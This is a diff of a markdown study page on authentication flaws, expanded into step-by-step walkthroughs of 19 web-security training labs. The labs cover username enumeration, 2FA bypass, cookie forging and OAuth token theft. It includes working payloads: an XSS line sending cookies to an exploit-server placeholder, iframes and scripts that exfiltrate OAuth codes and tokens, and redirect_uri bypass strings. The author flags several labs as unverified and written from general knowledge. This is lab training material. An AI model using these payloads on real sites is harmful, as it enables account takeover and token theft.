@@ -4,7 +4,34 @@
 
 > **In plain words:** Weak spots in passwords, two-factor codes, password resets and social login.
 
-**On this page:** [What it is](#what-it-is) · [Common causes](#common-causes) · [Example: registering a name that looks the same](#example-registering-a-name-that-looks-the-same) · [Types of authentication](#types-of-authentication) · [Password login](#password-login) · [Multi-factor authentication](#multi-factor-authentication) · [Other login features](#other-login-features) · [OAuth](#oauth) · [Mitigation](#mitigation)
+A login page asks one simple question: "Is it really you?" Let's see how many ways a website can get the answer wrong. Grab a coffee, this is a big one, and it's one of the most fun.
+
+**On this page:** [What it is](#what-it-is) · [Common causes](#common-causes) · [Example: registering a name that looks the same](#example-registering-a-name-that-looks-the-same) · [Impact](#impact) · [Types of authentication](#types-of-authentication) · [Labs: password login](#labs-password-login) · [Labs: two-factor codes](#labs-two-factor-codes) · [Labs: other login features](#labs-other-login-features) · [Labs: OAuth](#labs-oauth) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (19)</b></summary>
+
+1. [Usernames revealed by different replies](#lab-usernames-revealed-by-different-replies)
+2. [Usernames revealed by small differences](#lab-usernames-revealed-by-small-differences)
+3. [Usernames revealed by response time](#lab-usernames-revealed-by-response-time)
+4. [IP block that resets](#lab-ip-block-that-resets)
+5. [Usernames revealed by account lock](#lab-usernames-revealed-by-account-lock)
+6. [Several passwords in one request](#lab-several-passwords-in-one-request)
+7. [Simple 2FA bypass](#lab-simple-2fa-bypass)
+8. [Broken 2FA logic](#lab-broken-2fa-logic)
+9. [Brute-force the 2FA code](#lab-brute-force-the-2fa-code)
+10. ["Stay logged in" cookie](#lab-stay-logged-in-cookie)
+11. [Offline password cracking](#lab-offline-password-cracking)
+12. [Password reset with broken logic](#lab-password-reset-with-broken-logic)
+13. [Password reset poisoning via middleware](#lab-password-reset-poisoning-via-middleware)
+14. [Guess a password through "change password"](#lab-guess-a-password-through-change-password)
+15. [Authentication bypass via the implicit flow](#lab-authentication-bypass-via-the-implicit-flow)
+16. [Forced profile linking](#lab-forced-profile-linking)
+17. [Account hijacking via redirect_uri](#lab-account-hijacking-via-redirect_uri)
+18. [Stealing tokens through an open redirect](#lab-stealing-tokens-through-an-open-redirect)
+19. [Stealing tokens through a proxy page](#lab-stealing-tokens-through-a-proxy-page)
+
+</details>
 
 ## What it is
 
@@ -28,6 +55,13 @@ Weak login and session handling lets attackers steal passwords, keys or session 
 
 **Fix:** clean up the name in the same way at registration and at login, before checking whether it exists.
 
+## Impact
+
+- An attacker gets into someone's account and everything in it.
+- If that account belongs to an admin, the whole site may be lost.
+- One reused password can open accounts on other sites too.
+- Even a weak account can reveal internal pages with more to attack.
+
 ## Types of authentication
 
 | Factor | Example |
@@ -41,40 +75,94 @@ Problems usually come from:
 - **Weak protection** against brute-force attacks.
 - **Logic flaws** that let an attacker skip the check, known as broken authentication.
 
-## Password login
+## Labs: password login
 
-### 1. Usernames revealed by different replies
+### Lab: Usernames revealed by different replies
 
-Use Intruder with the username list and compare response lengths. Then test the passwords for the valid name.
+**Goal:** Find a valid username and its password.
 
-### 2. Usernames revealed by small differences
+**Method:** The site says one thing for an unknown user and another for a wrong password.
 
-1. In Intruder, use **Grep - Extract** on `Invalid username or password.`
-2. Look for a reply with slightly different text.
-3. Test the passwords for that username.
+**Steps**
 
-### 3. Usernames revealed by response time
+1. Send a failed login to Intruder and mark the username.
+2. Load the username list and start the attack.
+3. Sort by length. One reply differs: "Incorrect password". That username exists.
+4. Put it in the request, mark the password and load the password list.
+5. The `302` reply shows the right password. Log in.
 
-*To study.* Reference: [walkthrough by dollarboysushil](https://infosecwriteups.com/authentication-vulnerabilities-lab-5-username-enumeration-via-response-timing-16b07552275a).
+### Lab: Usernames revealed by small differences
 
-### 4. IP block that resets
+**Goal:** Find a valid username when the messages look the same.
 
-The counter resets after a successful login.
+**Method:** A tiny typing difference, such as a missing full stop, gives it away.
 
-1. Make a list that switches between your own correct login and one guess for the victim.
-2. In the resource pool, set the maximum concurrent requests to 1.
-3. Start the attack.
+**Steps**
 
-### 5. Usernames revealed by account lock
+1. Send a failed login to Intruder and mark the username.
+2. In **Settings > Grep - Extract**, select the text `Invalid username or password.`
+3. Start the attack and sort by the extracted column.
+4. One message has a space instead of the full stop. That is the valid username.
+5. Repeat with the password list and look for the `302`.
 
-Only real accounts show "too many attempts".
+### Lab: Usernames revealed by response time
 
-1. Try each username several times. The longest reply shows the real name.
-2. Test the passwords for that name. The reply that looks different is the correct password.
+**Goal:** Find a valid username by listening to the clock.
 
-### 6. Several passwords in one request
+**Method:** The site checks the password only if the user exists. A very long password makes that check noticeably slower.
 
-If the login uses JSON, send a list of passwords:
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. Send a login to Repeater. After several failures your IP address is blocked.
+2. Add `X-Forwarded-For: 1`. A new number each time avoids the block.
+3. Use a password of about 100 characters. Your own username takes longer than an unknown one.
+4. In Intruder, choose a **Pitchfork** attack. Mark the header number and the username.
+5. Use numbers 1 to 100 for the header and the username list for the name.
+6. Show the **Response received** column. The slowest reply is the valid user. Repeat to be sure.
+7. Run it again for the password and look for the `302`.
+
+Reference: [walkthrough by dollarboysushil](https://infosecwriteups.com/authentication-vulnerabilities-lab-5-username-enumeration-via-response-timing-16b07552275a).
+
+### Lab: IP block that resets
+
+**Goal:** Guess the password for `carlos` without being blocked.
+
+**Method:** The failure counter goes back to zero when you log in correctly.
+
+**Steps**
+
+1. Notice that you are blocked after 3 wrong logins, but a correct one resets the count.
+2. Make a username list that alternates `wiener`, `carlos`, `wiener`, `carlos`.
+3. Make a password list that alternates your own password with one guess.
+4. In Intruder, use **Pitchfork** and set the resource pool to 1 request at a time.
+5. Start it. The `302` for `carlos` shows the password.
+
+### Lab: Usernames revealed by account lock
+
+**Goal:** Find a valid username and password.
+
+**Method:** Only real accounts can be locked, so the lock message is the clue.
+
+**Steps**
+
+1. In Intruder, choose **Cluster bomb**. Mark the username and add an empty position after the password.
+2. Use the username list, and null payloads set to 5, so each name is tried 5 times.
+3. The longer reply, "too many incorrect login attempts", shows a real user.
+4. Now test the password list for that user, with **Grep - Extract** on the error message.
+5. One reply has no error. Wait a minute for the lock to end, then log in with it.
+
+### Lab: Several passwords in one request
+
+**Goal:** Avoid the login limit.
+
+**Method:** The login uses JSON and accepts a list of passwords, so 100 guesses count as one.
+
+**Steps**
+
+1. Send the login request to Repeater. The body is JSON.
+2. Replace the password with a list of all candidates:
 
 ```json
 {
@@ -83,127 +171,223 @@ If the login uses JSON, send a list of passwords:
 }
 ```
 
-A `302` reply means one of them worked.
+3. Send it. A `302` means one was right.
+4. Right-click, choose **Show response in browser** and open the page as `carlos`.
 
-### 7. HTTP Basic authentication
+### Good to know: HTTP Basic authentication
 
-The browser sends the username and password in every request, only encoded, not encrypted:
+The browser sends the username and password with every request, only encoded, not encrypted:
 
 ```http
 Authorization: Basic base64(username:password)
 ```
 
-## Multi-factor authentication
+## Labs: two-factor codes
 
-### 8. Simple 2FA bypass
+### Lab: Simple 2FA bypass
 
-The user is already logged in before entering the code. Skip the code page and open the account page directly.
+**Goal:** Log in as `carlos` without the code.
 
-### 9. Broken 2FA logic
+**Method:** The site logs you in after the password and only *asks* for the code afterwards.
 
-1. `GET /login2` sends a code, and `POST /login2` checks it.
-2. Change the `verify` parameter to the victim in the `GET` request, so a code is created for them.
-3. Change it in the `POST` request too, and brute-force the code.
+**Steps**
 
-### 10. Brute-force the 2FA code
+1. Log in to your own account and note the address of the account page.
+2. Log out. Log in as `carlos` with his password.
+3. When you are asked for the code, change the URL to `/my-account`.
+4. You're in. The code was never checked.
 
-*To do with a Burp macro,* which logs in again before each guess.
+### Lab: Broken 2FA logic
 
-## Other login features
+**Goal:** Log in as `carlos` knowing only his username.
 
-### 11. "Stay logged in" cookie
+**Method:** A `verify` value decides whose code is checked, and you can change it.
 
-The cookie is built like this:
+**Steps**
+
+1. Log in as yourself and look at `GET /login2` and `POST /login2`.
+2. Log out. Send `GET /login2` with `verify=carlos`. This creates a code for him.
+3. Send `POST /login2` to Intruder with `verify=carlos` and mark the code.
+4. Try every number from 0000 to 9999.
+5. Open the `302` response in your browser.
+
+### Lab: Brute-force the 2FA code
+
+**Goal:** Guess the code although two wrong tries log you out.
+
+**Method:** A Burp macro logs in again before each guess.
+
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. Log in as `carlos` and see that you are logged out after 2 wrong codes.
+2. In **Settings > Sessions**, add a session handling rule that covers all URLs.
+3. Add the action **Run a macro** and record `GET /login`, `POST /login` and `GET /login2`.
+4. Test the macro. The last reply should ask for the code.
+5. Send `POST /login2` to Intruder, mark `mfa-code` and use numbers 0000 to 9999.
+6. Set the resource pool to 1 request at a time and start.
+7. Open the `302` response in your browser. If none appears, run it again, because the code changes.
+
+## Labs: other login features
+
+### Lab: "Stay logged in" cookie
+
+**Goal:** Open the account of `carlos` by building his cookie.
+
+**Method:** The cookie is only the username and an MD5 hash of the password, so it can be recreated:
 
 ```text
 base64(username + ':' + md5(password))
 ```
 
-1. Log in with **Stay logged in** and decode the cookie.
-2. Send a `GET` request for the account page to Intruder and remove the session cookie.
-3. Add these payload rules: hash with MD5, add the prefix `carlos:`, then encode with Base64.
-4. Run it with the password list.
+**Steps**
 
-### 12. Crack a password offline
+1. Log in with **Stay logged in** and decode the cookie to see this format.
+2. Log out. Send `GET /my-account` with the cookie to Intruder.
+3. Mark the cookie and load the password list.
+4. Add payload rules in this order: hash with MD5, add the prefix `carlos:`, encode with Base64.
+5. Start it. The reply that contains **Update email** used the right cookie.
 
-1. Post a comment that sends the victim's cookie to your exploit server:
+### Lab: Offline password cracking
+
+**Goal:** Steal the cookie, then recover the password at home.
+
+**Method:** Stored XSS sends you the cookie, and its MD5 hash can be looked up.
+
+**Steps**
+
+1. Post this comment:
 
 ```html
 <script>document.location='//YOUR-EXPLOIT-SERVER.exploit-server.net/'+document.cookie</script>
 ```
 
-2. Decode the "stay logged in" cookie from the log.
-3. Crack the MD5 hash to get the password.
+2. Open the exploit server's log and copy the victim's `stay-logged-in` cookie.
+3. Decode it from Base64. It shows `carlos:` and a hash.
+4. Crack the hash with a wordlist.
+5. Log in as `carlos` and delete the account.
 
-### 13. Broken password reset
+### Lab: Password reset with broken logic
 
-A reset link should contain a token that belongs to one user, expires quickly and works once. In this lab, the server does not check it.
+**Goal:** Set a new password for `carlos`.
 
-1. Request a reset for your own account and open the link.
-2. Submit a new password and intercept the request.
-3. Change the username to `carlos`.
+**Method:** The link contains a token, but the server never checks it when you submit the form.
 
-### 14. Password reset poisoning
+**Steps**
 
-The site builds the reset link from a header.
+1. Request a reset for your own account and open the link in the email.
+2. Set a new password and send that request to Repeater.
+3. Delete the token value in both the URL and the body. It still works, so it isn't checked.
+4. Change the username to `carlos` and send it.
+5. Log in as `carlos` with the new password.
 
-1. Intercept a reset request and change the username to `carlos`.
-2. Add a header with your exploit server:
+### Lab: Password reset poisoning via middleware
+
+**Goal:** Make the site send the victim's reset token to you.
+
+**Method:** The site builds the link in the email from a header you control.
+
+**Steps**
+
+1. Send `POST /forgot-password` to Repeater.
+2. Add this header and change the username to `carlos`:
 
 ```http
 X-Forwarded-Host: YOUR-EXPLOIT-SERVER.exploit-server.net
 ```
 
-3. When `carlos` opens the link, the token appears in your log.
-4. Use that token to set a new password.
+3. Send it. `carlos` clicks the link, and the token appears in your exploit server's log.
+4. Open your own valid reset link and replace the token with his.
+5. Set a new password and log in as `carlos`.
 
-### 15. Guess a password through "change password"
+### Lab: Guess a password through "change password"
 
-1. Intercept a password change and set the username to `carlos`.
-2. Enter two **different** new passwords.
-3. Brute-force the current password. "New passwords do not match" shows that it is correct.
+**Goal:** Find the password for `carlos`.
 
-## OAuth
+**Method:** With two different new passwords, the error message tells you whether the current one was right, and the account is never locked.
 
-OAuth lets a site request limited access to a user's account on another service. The `scope` parameter says what access it wants.
+**Steps**
+
+1. Log in and send a password change to Intruder.
+2. Change the username to `carlos` and enter two **different** new passwords.
+3. Mark the current password and load the list.
+4. Add a **Grep - Match** rule for `New passwords do not match`.
+5. The reply with that text used the correct password. Log in with it.
+
+## Labs: OAuth
+
+OAuth is the "Log in with..." button. It lets a site ask another service for limited access to your account. The `scope` value says what it wants.
 
 | Step | Authorization code flow | Implicit flow |
 |---|---|---|
 | 1 | Authorization request | Authorization request |
-| 2 | User logs in and agrees | User logs in and agrees |
-| 3 | Code is returned | Access token is returned |
-| 4 | Site requests a token | API call |
-| 5 | Token is returned | Data is returned |
+| 2 | You log in and agree | You log in and agree |
+| 3 | A code is returned | An access token is returned |
+| 4 | The site swaps the code for a token | API call |
+| 5 | The token is returned | Your data is returned |
 | 6 | API call | |
-| 7 | Data is returned | |
+| 7 | Your data is returned | |
 
-### First, look for information
-
-Try these addresses on the authorization server:
+**First, look around.** These addresses on the authorization server often describe its features:
 
 ```text
 /.well-known/oauth-authorization-server
 /.well-known/openid-configuration
 ```
 
-### 16. Implicit flow bypass
+### Lab: Authentication bypass via the implicit flow
 
-The site trusts the user details sent with the token. Change the username and email address in the final request to log in as the victim.
+**Goal:** Log in as `carlos`.
 
-### 17. Forced profile linking
+**Method:** The site trusts the email address sent with the token and never checks that they belong together.
 
-1. Choose to link a social media profile, intercept the linking request, copy its URL and drop it.
-2. Put the URL in an iframe on the exploit server and deliver it to the victim.
-3. Log in with your social media profile. You enter the victim's account.
+**Steps**
 
-### 18. Hijacking through `redirect_uri`
+1. Log in with the social account and watch the requests in Burp.
+2. Find `POST /authenticate`. It contains an email address, username and token.
+3. Send it to Repeater and change the email address to `carlos@carlos-montoya.net`.
+4. Send it, choose **Request in browser** and open the link. You are `carlos`.
 
-1. Log out and in again, and find the `GET /auth?client_id=...` request.
-2. Change `redirect_uri` to your exploit server. The code appears in the log.
-3. Put that address in an iframe and deliver it.
-4. Use the victim's code to log in.
+### Lab: Forced profile linking
 
-If the address is checked, try these:
+**Goal:** Reach the admin panel.
+
+**Method:** The linking request has no `state` value, so it works for whoever opens it. That is CSRF.
+
+**Steps**
+
+1. Log in and choose to attach a social profile, with intercept on.
+2. Forward requests until you see `GET /oauth-linking?code=...`. Copy the URL and **drop** the request, so the code stays unused.
+3. On the exploit server, put it in an iframe and deliver it:
+
+```html
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/oauth-linking?code=STOLEN-CODE"></iframe>
+```
+
+4. Log out, then log in with your social profile. It is now linked to the admin's account.
+5. Open the admin panel and delete `carlos`.
+
+### Lab: Account hijacking via redirect_uri
+
+**Goal:** Steal the admin's login code.
+
+**Method:** The OAuth server sends the code to any address in `redirect_uri`.
+
+**Steps**
+
+1. Log in, log out and log in again. Find `GET /auth?client_id=...`.
+2. In Repeater, change `redirect_uri` to your exploit server. The code appears in your log, so it isn't checked.
+3. Put that URL in an iframe on the exploit server and deliver it:
+
+```html
+<iframe src="https://oauth-YOUR-OAUTH-SERVER.oauth-server.net/auth?client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER.exploit-server.net&response_type=code&scope=openid%20profile%20email"></iframe>
+```
+
+4. Copy the victim's code from the log.
+5. Open `/oauth-callback?code=STOLEN-CODE` on the site. You are the admin.
+
+If the address *is* checked, try to confuse the check:
 
 ```text
 https://default-host.com &@foo.evil-user.net#@bar.evil-user.net/
@@ -211,10 +395,63 @@ https://oauth-authorization-server.com/?client_id=123&redirect_uri=client-app.co
 localhost.evil-user.net
 ```
 
-### Still to complete
+### Lab: Stealing tokens through an open redirect
 
-- Stealing OAuth tokens through an open redirect
-- Stealing OAuth tokens through a proxy page
+**Goal:** Get the admin's API key.
+
+**Method:** `redirect_uri` must stay on the site, but `/../` lets you move to a page that redirects elsewhere.
+
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. Find the open redirect. **Next post** uses `/post/next?path=...` and accepts any address.
+2. Combine both in `redirect_uri`:
+
+```text
+https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post/next?path=https://YOUR-EXPLOIT-SERVER.exploit-server.net/exploit
+```
+
+3. The token arrives after `#`, which servers can't see. Host this script to send it to your log:
+
+```html
+<script>
+if (!document.location.hash) {
+  window.location = 'https://oauth-YOUR-OAUTH-SERVER.oauth-server.net/auth?client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post/next?path=https://YOUR-EXPLOIT-SERVER.exploit-server.net/exploit/&response_type=token&nonce=399721827&scope=openid%20profile%20email';
+} else {
+  window.location = '/?' + document.location.hash.substr(1);
+}
+</script>
+```
+
+4. Deliver it and copy the token from the log.
+5. Send `GET /me` to the OAuth server with `Authorization: Bearer` and the stolen token.
+6. Submit the API key from the reply.
+
+### Lab: Stealing tokens through a proxy page
+
+**Goal:** Get the admin's API key when there is no open redirect.
+
+**Method:** The comment form sends its own address to its parent page with `postMessage`, and it doesn't care who the parent is.
+
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. Open `/post/comment/comment-form` and read its script. It posts `window.location.href` to any parent.
+2. Use `/../` in `redirect_uri` to end up on that form.
+3. Host this page and deliver it:
+
+```html
+<iframe src="https://oauth-YOUR-OAUTH-SERVER.oauth-server.net/auth?client_id=YOUR-CLIENT-ID&redirect_uri=https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post/comment/comment-form&response_type=token&nonce=-1552239120&scope=openid%20profile%20email"></iframe>
+<script>
+window.addEventListener('message', function(e) {
+  fetch("/" + encodeURIComponent(e.data.data));
+}, false);
+</script>
+```
+
+4. The token appears in your log. Use it with `GET /me`, as in the previous lab.
 
 ## Mitigation
 
